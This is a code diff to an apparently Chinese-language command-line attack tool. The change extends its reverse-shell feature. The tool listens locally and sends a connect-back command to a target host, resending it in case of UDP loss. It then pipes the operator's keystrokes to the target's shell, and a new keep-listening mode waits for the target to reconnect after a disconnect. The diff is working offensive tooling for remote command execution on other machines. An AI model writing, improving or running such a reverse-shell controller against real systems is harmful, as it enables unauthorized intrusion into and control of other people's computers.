@@ -26,21 +26,40 @@ def register(commands, defaults):
     shell.set_defaults(**dict(defaults))
     add_target(shell)
     add_port(shell)
+    shell.add_argument(
+        "--keep-listening",
+        action="store_true",
+        help="目标断开后继续监听并等待再次连回，Ctrl+C 结束",
+    )
+    shell.add_argument(
+        "--retry-command",
+        type=int,
+        default=1,
+        metavar="COUNT",
+        help="连接命令最多下发几次（UDP 丢包时重试），默认 1",
+    )
+    shell.add_argument(
+        "--retry-interval",
+        type=float,
+        default=2.0,
+        metavar="SECONDS",
+        help="两次下发连接命令之间的等待秒数，默认 2",
+    )
     shell.set_defaults(shell=True)
 
 
 def run_shell(arguments):
     """启动反弹终端：本机监听、下发连接命令，并把本机终端接到会话上。"""
     log = cli_log.LOG
-    host = get_ip(arguments.ip)[0]
+    hosts = get_ip(arguments.ip)
+    if len(hosts) != 1:
+        print("[-] 反弹终端一次只能连接一个目标地址")
+        return 1
+    host = hosts[0]
     server = ShellServer(port=0, local_ip=None, target=host)
     server.start()
     try:
-        listen_host = (
-            server.callback_host()
-            if hasattr(server, "callback_host")
-            else server.address
-        )
+        listen_host = server.callback_host()
         print(
             "本机监听 %s:%d，脚本服务端口 %d"
             % (listen_host, server.port, server.http_port),
@@ -48,19 +67,30 @@ def run_shell(arguments):
         )
         command = server.command()
         print("向 %s 下发连接命令（%d 个字符）" % (host, len(command)), flush=True)
-        send_command(
-            host,
-            command,
-            port=arguments.p,
-            report=lambda message: cli_log.report(message, "反弹终端"),
-        )
+        attempts = max(1, int(getattr(arguments, "retry_command", 1) or 1))
+        interval = max(0.0, float(getattr(arguments, "retry_interval", 2.0) or 0))
+        for attempt in range(attempts):
+            if getattr(server, "connected", False):
+                break
+            send_command(
+                host,
+                command,
+                port=arguments.p,
+                report=lambda message: cli_log.report(message, "反弹终端"),
+            )
+            if attempt + 1 < attempts and not getattr(server, "connected", False):
+                sleep(interval)
         log.info(
             "反弹终端",
             "反弹终端",
             "目标：%s；监听端口：%d" % (host, server.port),
         )
         try:
-            relay_shell(server, host)
+            relay_shell(
+                server,
+                host,
+                keep_listening=bool(getattr(arguments, "keep_listening", False)),
+            )
         except KeyboardInterrupt:
             print("\n已结束会话", flush=True)
     finally:
@@ -69,11 +99,11 @@ def run_shell(arguments):
     return 0
 
 
-def relay_shell(server, host):
+def relay_shell(server, host, keep_listening=False):
     """把本机终端与目标会话接起来：本机输入发过去，目标输出回显。"""
     if sys.stdin is None:
         print("当前没有可用的标准输入，只显示目标输出；按 Ctrl+C 结束", flush=True)
-        _stream_shell(server)
+        _stream_shell(server, keep_listening=keep_listening)
         return
     lines = Queue()
     Thread(target=_read_stdin, args=(lines,), daemon=True).start()
@@ -87,7 +117,14 @@ def relay_shell(server, host):
                 print("目标已连回，可以直接输入命令：", flush=True)
             sys.stdout.write(output)
             sys.stdout.flush()
+        if server.connected and not announced:
+            announced = True
+            print("目标已连回，可以直接输入命令：", flush=True)
         if announced and not server.connected:
+            if keep_listening:
+                announced = False
+                print("目标已断开，继续等待目标重新连回", flush=True)
+                continue
             print("目标已断开", flush=True)
             return
         try:
@@ -126,7 +163,7 @@ def _read_stdin(lines):
     lines.put(None)
 
 
-def _stream_shell(server):
+def _stream_shell(server, keep_listening=False):
     """没有标准输入时只回显目标输出，直到连接断开或用户中断。"""
     announced = False
     try:
@@ -138,7 +175,14 @@ def _stream_shell(server):
                     print("目标已连回，正在显示输出：", flush=True)
                 sys.stdout.write(output)
                 sys.stdout.flush()
+            if server.connected and not announced:
+                announced = True
+                print("目标已连回，正在显示输出：", flush=True)
             elif announced and not server.connected:
+                if keep_listening:
+                    announced = False
+                    print("目标已断开，继续等待目标重新连回", flush=True)
+                    continue
                 print("目标已断开", flush=True)
                 return
             sleep(0.2)
